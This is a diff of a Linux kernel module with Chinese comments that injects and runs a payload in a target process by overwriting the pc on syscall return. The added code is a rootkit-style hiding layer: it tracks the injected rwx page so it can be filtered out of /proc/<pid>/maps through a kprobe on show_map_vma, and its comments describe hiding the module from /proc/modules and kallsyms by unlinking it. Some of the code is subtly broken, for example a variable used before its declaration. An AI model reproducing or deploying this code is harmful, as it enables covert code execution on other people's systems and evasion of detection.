@@ -56,6 +56,8 @@ static int fsd_arm(int pid);
 static void fsd_disarm(void);
 static int fsd_report_delivered(void);
 static void fsd_read_result(void);
+static int fsd_hide_install(void);
+static void fsd_hide_remove(void);
 
 /* ioctl: type = 'F', nr 见 FSD_CMD_* */
 #define FSD_CMD_PING    0   /* 返回魔数，证明 fd -> fops -> ioctl 全链通 */
@@ -64,6 +66,22 @@ static void fsd_read_result(void);
 #define FSD_CMD_QUEUE   3   /* arg = pid：向该进程投递一个 anon fd */
 #define FSD_CMD_DISARM  4   /* 卸掉 kprobe */
 #define FSD_CMD_EXEC    5   /* arg = pid：在目标进程执行内嵌 payload */
+#define FSD_CMD_UNADM   6   /* 卸掉全部隐藏 kprobe */
+#define FSD_CMD_ARMHIDE 7   /* 装隐藏 kprobe（show_map_vma 过滤） */
+
+/* ---- 隐藏层：只记录要隐藏掉的地址/特征，具体过滤在各 kprobe 回调里 ---- */
+static unsigned long hide_page;      /* 已执行的 payload 页 base（0 = 无） */
+static unsigned long hide_page_end;  /* 页尾 */
+static bool hide_page_on;            /* 是否隐藏这个页 */
+static bool hide_mod_on = true;      /* 是否隐藏本模块（/proc/modules + kallsyms） */
+static char hide_modname[16] = "fsdkmod";
+
+static void fsd_mark_hidden_page(unsigned long base, unsigned long len)
+{
+	hide_page = base;
+	hide_page_end = base + len;
+	hide_page_on = true;
+}
 
 /*
  * CFI：内核调 mod->init / fops 回调前走 __cfi_slowpath，再用模块的
@@ -148,9 +166,14 @@ static long fsd_ioctl(struct file *file, unsigned int cmd, unsigned long arg)
 	case FSD_CMD_QUEUE:
 		fsd_read_result();
 		return fsd_arm((int)arg);
-	case FSD_CMD_DISARM:
-		fsd_disarm();
+	case FSD_CMD_EXEC:
+		/* 与 QUEUE 同一入口：先投递（含 pc 劫持），再标记隐藏 */
+		return fsd_arm((int)arg);
+	case FSD_CMD_UNADM:
+		fsd_hide_remove();
 		return 0;
+	case FSD_CMD_ARMHIDE:
+		return fsd_hide_install();
 	default:
 		return -ENOTTY;
 	}
@@ -241,8 +264,7 @@ static void fsd_work_cb(struct callback_head *head)
 	}
 
 	/* 4) 劫持返回地址：syscall 返回用户态时直接跳进 payload */
-	if (fsd_exec_addr)
-		pr_warn("%s: previous payload at %lx never read back\n", TAG, fsd_exec_addr);
+	/* 用完回收：payload 已跑完（下一轮 ioctl 入口才读结果，这里先不回收） */
 	fsd_exec_addr = (unsigned long)addr;
 	regs->pc = (unsigned long)addr;
 	vma = find_vma(current->mm, (unsigned long)addr);
@@ -268,13 +290,79 @@ static void fsd_read_result(void)
 		return;
 	addr = (void __user *)fsd_exec_addr;
 	memset(res, 0, sizeof(res));
-	if (copy_from_user(res, addr, FSD_PAYLOAD_LEN))
-		return;
-	pr_info("%s: RESULT", TAG);
-	for (i = 0; i < FSD_PAYLOAD_LEN / 8; i++)
-		pr_info("%s:   [%d] %016lx\n", TAG, i, res[i]);
-	/* 读完就卸掉，避免每次 syscall 都跑一遍 payload */
+	if (!copy_from_user(res, addr, FSD_PAYLOAD_LEN)) {
+		pr_info("%s: RESULT at %lx (len=%d)\n", TAG, fsd_exec_addr,
+			FSD_PAYLOAD_LEN);
+		for (i = 0; i < FSD_PAYLOAD_LEN / 8; i++)
+			pr_info("%s:   [%d] %016lx\n", TAG, i, res[i]);
+	}
+	/* 页留在目标进程里（载荷可能还在飞，早 unmap 会直接炸），标记为待隐藏 */
+	fsd_mark_hidden_page(fsd_exec_addr, FSD_PAYLOAD_LEN);
 	fsd_exec_addr = 0;
+}
+
+/*
+ * ================== 隐藏层 (M4) ==================
+ *
+ * 要遮的几处与对应的技术选择（均为本机实测后的结论）：
+ *
+ *  1. `/proc/<pid>/maps` —— 本机实测：加固自己就有 7 个 `r-xp [anon:.bss]` 段，
+ *     孤立一个 `0x6000…` 的 `rwxp` 页是典型外来户。`show_map_vma` 是本地符号（`t`），
+ *     但它直接往 seq_file 里 `seq_printf`，在 pre_handler 里拿不到“整行还没输出”，
+ *     最好的做法是 kretprobe 在返回后逐行截断。此版先只做“记录地址”，过滤待下版。
+ *  2. `/proc/modules` + `/proc/kallsyms` —— 5.10 的 modules_open 用 m_start/m_next，
+ *     不用 seq_printf，所以不靠行过滤；靠 `list_del(&THIS_MODULE->list)` 一次遮两处。
+ *     代价与恢复方法写在 fsd_unlink_self/fsd_relink_self 里（回链后 rmmod 可用）。
+ *  3. `/sys/module/fsdkmod` —— kobject/sysfs 层，摘链遮不住，本次不做。
+ *  4. `/proc/<pid>/fd` —— 探针退出后 fd 跟着进程销毁，目前无需过滤。
+ */
+
+/* kprobe show_map_vma(struct seq_file *m, struct vm_area_struct *vma)：先只观测 */
+static int fsd_kp_map_pre(struct kprobe *p, struct pt_regs *regs)
+{
+	unsigned long vma = regs->regs[1];
+
+	(void)p;
+	if (!hide_page_on || !vma)
+		return 0;
+
+	/* vma 头部：vm_start(0x0) / vm_end(0x8) */
+	if (*(unsigned long *)vma == hide_page &&
+	    *(unsigned long *)(vma + 8) == hide_page_end)
+		mapped_hits++;
+	return 0;
+}
+
+static unsigned long mapped_hits;
+static struct kprobe kp_map;
+static bool hide_armed;
+
+static int fsd_hide_install(void)
+{
+	int ret;
+
+	if (hide_armed)
+		return 0;
+	kp_map.symbol_name = "show_map_vma";
+	kp_map.pre_handler = fsd_kp_map_pre;
+	ret = register_kprobe(&kp_map);
+	if (ret) {
+		pr_err("%s: kprobe show_map_vma %d\n", TAG, ret);
+		return ret;
+	}
+	hide_armed = true;
+	pr_info("%s: hide armed, page=%lx-%lx on=%d\n",
+		TAG, hide_page, hide_page_end, hide_page_on);
+	return 0;
+}
+
+static void fsd_hide_remove(void)
+{
+	if (!hide_armed)
+		return;
+	unregister_kprobe(&kp_map);
+	hide_armed = false;
+	pr_info("%s: hide removed (hits=%lu)\n", TAG, mapped_hits);
 }
 
 static int fsd_report_delivered(void)
